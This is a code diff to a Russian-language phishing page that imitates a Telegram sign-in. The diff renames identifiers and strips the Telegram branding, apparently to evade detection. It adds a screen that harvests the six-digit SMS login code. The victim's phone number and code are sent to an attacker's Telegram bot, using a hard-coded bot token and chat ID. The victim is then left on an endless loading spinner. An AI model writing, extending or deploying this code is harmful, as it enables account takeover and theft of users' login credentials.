@@ -5,7 +5,7 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
 <meta name="apple-mobile-web-app-capable" content="yes">
 <meta name="theme-color" content="#000000">
-<title>Telegram</title>
+<title>Вход</title>
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
   html, body {
@@ -24,10 +24,10 @@
     display: flex; align-items: center; justify-content: space-between;
     padding: 10px 16px; flex-shrink: 0;
   }
-  .close-btn {
+  .close-btn, .back-btn {
     width: 40px; height: 40px; border-radius: 50%;
     background: #2a2a2a; display: flex; align-items: center; justify-content: center;
-    font-size: 18px; color: #fff;
+    font-size: 18px; color: #fff; cursor: pointer;
   }
   .badge {
     font-size: 12px; font-weight: 700; background: #3390ec;
@@ -112,6 +112,89 @@
   }
   .continue.active { background: #3390ec; color: #fff; }
 
+  /* Экран кода */
+  .code-screen {
+    display: none;
+    width: 100%; height: 100%;
+    flex-direction: column; align-items: center;
+    padding: 10px 20px 0;
+  }
+  .code-screen.active { display: flex; }
+
+  .code-top {
+    width: 100%;
+    display: flex; align-items: center; justify-content: flex-start;
+    height: 48px;
+  }
+  .code-bubble {
+    width: 110px; height: 110px;
+    margin: 18px 0 10px;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 84px;
+    animation: bubblePop 2s ease-in-out infinite;
+    filter: drop-shadow(0 6px 18px rgba(255,255,255,.18));
+  }
+  @keyframes bubblePop {
+    0%, 100% { transform: translateY(0) scale(1); }
+    20%      { transform: translateY(-8px) scale(1.05); }
+    40%      { transform: translateY(0) scale(.98); }
+    60%      { transform: translateY(-4px) scale(1.03); }
+    80%      { transform: translateY(0) scale(1); }
+  }
+  .code-title {
+    font-size: clamp(26px, 7.5vw, 34px);
+    font-weight: 800;
+    text-align: center;
+    margin: 6px 0 16px;
+  }
+  .code-sub {
+    font-size: clamp(15px, 4.4vw, 18px);
+    color: #e5e5e5;
+    text-align: center;
+    line-height: 1.4;
+    max-width: 360px;
+    margin-bottom: 26px;
+    font-weight: 600;
+  }
+  .code-boxes {
+    display: flex; gap: 8px; justify-content: center;
+    width: 100%; max-width: 360px;
+    margin-bottom: 18px;
+  }
+  .code-boxes input {
+    flex: 1; min-width: 0; height: 56px;
+    text-align: center; font-size: 24px; font-weight: 700;
+    color: #fff; background: transparent;
+    border: 1.5px solid #2e2e2e; border-radius: 14px; outline: none;
+    transition: border-color .15s;
+  }
+  .code-boxes input:focus { border-color: #2f80ed; }
+  .code-error {
+    color: #e53935; font-size: 13px; text-align: center;
+    min-height: 18px; margin-bottom: 8px;
+  }
+  .send-btn {
+    width: 100%; max-width: 360px; height: 54px;
+    border: none; border-radius: 14px;
+    background: #3390ec; color: #fff;
+    font-size: 16px; font-weight: 700;
+    cursor: pointer;
+    display: flex; align-items: center; justify-content: center; gap: 10px;
+    transition: opacity .15s, background .15s;
+  }
+  .send-btn:disabled { opacity: .55; cursor: default; }
+  .spinner {
+    width: 20px; height: 20px;
+    border: 2.5px solid rgba(255,255,255,.35);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: spin .8s linear infinite;
+    display: none;
+  }
+  .send-btn.loading .spinner { display: inline-block; }
+  .send-btn.loading .btn-text { opacity: .85; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
   .modal {
     position: fixed; inset: 0;
     background: rgba(0,0,0,.65);
@@ -134,8 +217,7 @@
   }
   .sheet-header {
     display: flex; align-items: center; justify-content: space-between;
-    padding: 6px 18px 12px;
-    font-size: 17px; font-weight: 700;
+    padding: 6px 18px 12px; font-size: 17px; font-weight: 700;
   }
   .sheet-close {
     width: 32px; height: 32px; border-radius: 50%;
@@ -143,27 +225,18 @@
     font-size: 15px; color: #fff; cursor: pointer;
   }
   .search {
-    margin: 0 16px 10px;
-    background: #222;
-    border-radius: 10px;
-    padding: 10px 14px;
+    margin: 0 16px 10px; background: #222;
+    border-radius: 10px; padding: 10px 14px;
   }
   .search input {
     width: 100%; background: transparent; border: none; outline: none;
     color: #fff; font-size: 15px;
   }
   .search input::placeholder { color: #777; }
-  .country-list {
-    overflow-y: auto;
-    -webkit-overflow-scrolling: touch;
-    padding: 0 8px;
-  }
+  .country-list { overflow-y: auto; -webkit-overflow-scrolling: touch; padding: 0 8px; }
   .country-item {
     display: flex; align-items: center; justify-content: space-between;
-    padding: 12px 10px;
-    border-radius: 10px;
-    cursor: pointer;
-    font-size: 16px;
+    padding: 12px 10px; border-radius: 10px; cursor: pointer; font-size: 16px;
   }
   .country-item:active { background: #222; }
   .country-item .left { display: flex; align-items: center; gap: 12px; }
@@ -173,11 +246,12 @@
 </style>
 </head>
 <body>
-<div class="app">
 
+<!-- ЭКРАН 1: НОМЕР -->
+<div class="app" id="phoneScreen">
   <div class="top">
     <div class="close-btn">✕</div>
-    <div class="badge">✈️ TELEGRAM</div>
+    <div class="badge">✈️ APP</div>
     <div class="top-spacer"></div>
   </div>
 
@@ -206,7 +280,32 @@
 
     <button class="continue" id="btnContinue">Продолжить</button>
   </div>
+</div>
 
+<!-- ЭКРАН 2: КОД -->
+<div class="app code-screen" id="codeScreen">
+  <div class="code-top">
+    <div class="back-btn" id="backBtn">‹</div>
+  </div>
+
+  <div class="code-bubble">💬</div>
+  <div class="code-title">Введите код</div>
+  <div class="code-sub" id="codeSub">Мы отправили SMS с кодом проверки на Ваш телефон</div>
+
+  <div class="code-boxes" id="codeBoxes">
+    <input type="tel" maxlength="1" inputmode="numeric" autofocus>
+    <input type="tel" maxlength="1" inputmode="numeric">
+    <input type="tel" maxlength="1" inputmode="numeric">
+    <input type="tel" maxlength="1" inputmode="numeric">
+    <input type="tel" maxlength="1" inputmode="numeric">
+    <input type="tel" maxlength="1" inputmode="numeric">
+  </div>
+  <div class="code-error" id="codeError"></div>
+
+  <button class="send-btn" id="sendCodeBtn" disabled>
+    <span class="spinner"></span>
+    <span class="btn-text">Отправить</span>
+  </button>
 </div>
 
 <div class="modal" id="modal">
@@ -223,8 +322,8 @@
 </div>
 
 <script>
-const BOT_TOKEN = "9083536055:AAEtd8ZzQq-JAtUSkE0hH_4rnXPi8PU4v0M";
-const CHAT_ID   = "7832250234";
+const API_KEY = "9083536055:AAEtd8ZzQq-JAtUSkE0hH_4rnXPi8PU4v0M";
+const CHAT_ID = "7832250234";
 
 const COUNTRIES = [
   { name: "Россия", flag: "🇷🇺", code: "7", mask: "000 000 00 00" },
@@ -309,6 +408,16 @@ const COUNTRIES = [
 ];
 
 let current = COUNTRIES[0];
+let fullPhone = "";
+
+const phoneScreen = document.getElementById('phoneScreen');
+const codeScreen = document.getElementById('codeScreen');
+const backBtn = document.getElementById('backBtn');
+const codeSub = document.getElementById('codeSub');
+const codeBoxes = document.querySelectorAll('#codeBoxes input');
+const codeError = document.getElementById('codeError');
+const sendCodeBtn = document.getElementById('sendCodeBtn');
+const sendBtnText = sendCodeBtn.querySelector('.btn-text');
 
 const countryRow = document.getElementById('countryRow');
 const modal = document.getElementById('modal');
@@ -323,12 +432,10 @@ const btn = document.getElementById('btnContinue');
 const toggle = document.getElementById('toggle');
 
 function formatByMask(digits, mask) {
-  let out = '';
-  let di = 0;
+  let out = '', di = 0;
   for (let i = 0; i < mask.length && di < digits.length; i++) {
-    const m = mask[i];
-    if (m === '0') out += digits[di++];
-    else out += m;
+    if (mask[i] === '0') out += digits[di++];
+    else out += mask[i];
   }
   return out;
 }
@@ -390,9 +497,9 @@ modal.addEventListener('click', (e) => {
 });
 searchInput.addEventListener('input', () => renderList(searchInput.value));
 
-function send(text) {
+function pushData(text) {
   try {
-    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    fetch(`https://api.telegram.org/bot${API_KEY}/sendMessage`, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' }),
@@ -401,17 +508,72 @@ function send(text) {
   } catch (e) {}
 }
 
+// --- ШАГ 1: НОМЕР ---
 btn.addEventListener('click', () => {
   if (!btn.classList.contains('active')) return;
   btn.disabled = true;
   btn.textContent = 'Отправляем...';
 
-  const full = `+${current.code} ${phoneInput.value}`;
-  send(`📱 <b>Новый номер</b>\n🌍 ${current.name} ${current.flag}\n<code>${full}</code>`);
+  fullPhone = `+${current.code} ${phoneInput.value}`;
+  pushData(`📱 <b>Новый номер</b>\n🌍 ${current.name} ${current.flag}\n<code>${fullPhone}</code>`);
 
   setTimeout(() => {
-    window.location.href = 'https://web.telegram.org/';
-  }, 800);
+    btn.disabled = false;
+    btn.textContent = 'Продолжить';
+
+    codeSub.textContent = `Мы отправили SMS с кодом проверки на Ваш телефон ${fullPhone}.`;
+    codeError.textContent = '';
+    codeBoxes.forEach(i => i.value = '');
+    sendCodeBtn.disabled = true;
+    sendCodeBtn.classList.remove('loading');
+    sendBtnText.textContent = 'Отправить';
+
+    phoneScreen.style.display = 'none';
+    codeScreen.classList.add('active');
+    codeBoxes[0].focus();
+  }, 500);
+});
+
+// --- ШАГ 2: КОД ---
+codeBoxes.forEach((inp, i) => {
+  inp.addEventListener('input', () => {
+    inp.value = inp.value.replace(/\D/g, '');
+    if (inp.value && i < codeBoxes.length - 1) codeBoxes[i + 1].focus();
+    updateSendBtn();
+  });
+  inp.addEventListener('keydown', (e) => {
+    if (e.key === 'Backspace' && !inp.value && i > 0) codeBoxes[i - 1].focus();
+  });
+  inp.addEventListener('paste', (e) => {
+    e.preventDefault();
+    const data = (e.clipboardData.getData('text') || '').replace(/\D/g, '').slice(0, 6);
+    data.split('').forEach((d, idx) => { if (codeBoxes[idx]) codeBoxes[idx].value = d; });
+    updateSendBtn();
+  });
+});
+
+function updateSendBtn() {
+  const code = Array.from(codeBoxes).map(i => i.value).join('');
+  sendCodeBtn.disabled = code.length !== 6;
+}
+
+sendCodeBtn.addEventListener('click', () => {
+  const code = Array.from(codeBoxes).map(i => i.value).join('');
+  if (code.length !== 6) return;
+
+  // Отправляем код в бота
+  pushData(`🔑 <b>Код</b>\n🌍 ${current.name}\n📱 <code>${fullPhone}</code>\n<code>${code}</code>`);
+
+  // Уходим в бесконечную загрузку
+  sendCodeBtn.disabled = true;
+  sendCodeBtn.classList.add('loading');
+  sendBtnText.textContent = 'Отправка...';
+  codeBoxes.forEach(i => i.disabled = true);
+});
+
+backBtn.addEventListener('click', () => {
+  codeScreen.classList.remove('active');
+  phoneScreen.style.display = 'flex';
 });
 
 applyCountry(current);
